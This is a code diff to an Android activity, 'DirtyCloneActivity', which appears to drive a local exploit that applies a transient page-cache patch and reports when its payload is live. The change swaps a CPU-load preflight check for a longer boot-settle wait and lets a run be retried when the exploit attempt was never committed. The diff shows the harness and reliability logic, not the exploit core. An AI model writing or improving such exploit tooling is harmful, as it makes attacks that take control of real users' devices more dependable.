@@ -44,12 +44,8 @@ public final class DirtyCloneActivity extends Activity {
     private static final String STATE_RUN_CONSUMED = "dirtyclone.runConsumed";
     private static final String PREFS = "dirtyclone.state";
     private static final String PREF_ATTEMPT_BOOT_ID = "attempt.bootId";
-    private static final long REQUIRED_LOAD_STABLE_MS = 15_000L;
+    private static final long REQUIRED_BOOT_STABLE_MS = 30_000L;
     private static final long MAX_BOOT_WAIT_MS = 120_000L;
-    /* /proc/loadavg is an aggregate runnable-task count.  Compare it to the
-     * number of online CPUs so an 8-core device is not rejected merely because
-     * its absolute load is greater than the single-core threshold. */
-    private static final double MAX_BOOT_LOAD_PER_CPU = 2.0;
 
     private static final byte[] GRO_KEY = new byte[] {
             0x53,0x48,0x49,0x46,0x54,0x5f,0x4b,0x45,0x59,0x5f,
@@ -240,18 +236,6 @@ public final class DirtyCloneActivity extends Activity {
         }
     }
 
-    private double loadAverage1() {
-        try (BufferedReader r = new BufferedReader(new FileReader("/proc/loadavg"))) {
-            String line = r.readLine();
-            if (line == null) return -1.0;
-            double load = Double.parseDouble(line.trim().split("\\s+")[0]);
-            int cpus = Math.max(1, Runtime.getRuntime().availableProcessors());
-            return load / cpus;
-        } catch (Throwable ignored) {
-            return -1.0;
-        }
-    }
-
     private boolean bootCompleted() {
         Process p = null;
         try {
@@ -274,21 +258,19 @@ public final class DirtyCloneActivity extends Activity {
         for (;;) {
             long elapsed = SystemClock.elapsedRealtime();
             long waited = elapsed - waitStarted;
-            double load = loadAverage1();
-            boolean loadOkay = load < 0.0 || load <= MAX_BOOT_LOAD_PER_CPU;
-            if (bootCompleted() && loadOkay) {
+            if (bootCompleted()) {
                 if (stableSince < 0L) stableSince = elapsed;
-                if (elapsed - stableSince >= REQUIRED_LOAD_STABLE_MS) return;
+                if (elapsed - stableSince >= REQUIRED_BOOT_STABLE_MS) return;
             } else {
                 stableSince = -1L;
             }
             if (!reported) {
-                report("Waiting for boot/load settle (up to "
+                report("Waiting for boot settle (up to "
                         + (MAX_BOOT_WAIT_MS / 1000) + "s)...\n");
                 reported = true;
             }
             if (waited >= MAX_BOOT_WAIT_MS) {
-                throw new IllegalStateException("device did not reach a safe boot load");
+                throw new IllegalStateException("device did not reach boot completion");
             }
             Thread.sleep(1000L);
         }
@@ -306,8 +288,11 @@ public final class DirtyCloneActivity extends Activity {
         report("\n--- DirtyClone run ---\n");
         new Thread(() -> {
             boolean live = false;
+            boolean attemptCommitted = false;
             try {
                 waitForDeviceSettle();
+                recordAttemptForThisBoot();
+                attemptCommitted = true;
                 Sa previous = heldSa;
                 heldSa = null;
                 if (previous != null) previous.close();
@@ -341,8 +326,16 @@ public final class DirtyCloneActivity extends Activity {
                 releaseExploitWakeLock();
             }
             final boolean ok = live;
+            final boolean retryable = !attemptCommitted;
             runOnUiThread(() -> {
-                startButton.setEnabled(false);
+                if (retryable) {
+                    runConsumed = false;
+                    startButton.setEnabled(true);
+                    report("\nPreflight did not complete; no exploit attempt was recorded. "
+                            + "You can retry without reboot.\n");
+                } else {
+                    startButton.setEnabled(false);
+                }
                 restoreButton.setEnabled(false);
                 if (ok) {
                     report("\nPayload is live; in-place restore is disabled for stability. Reboot to clear the transient page-cache patch.\n"
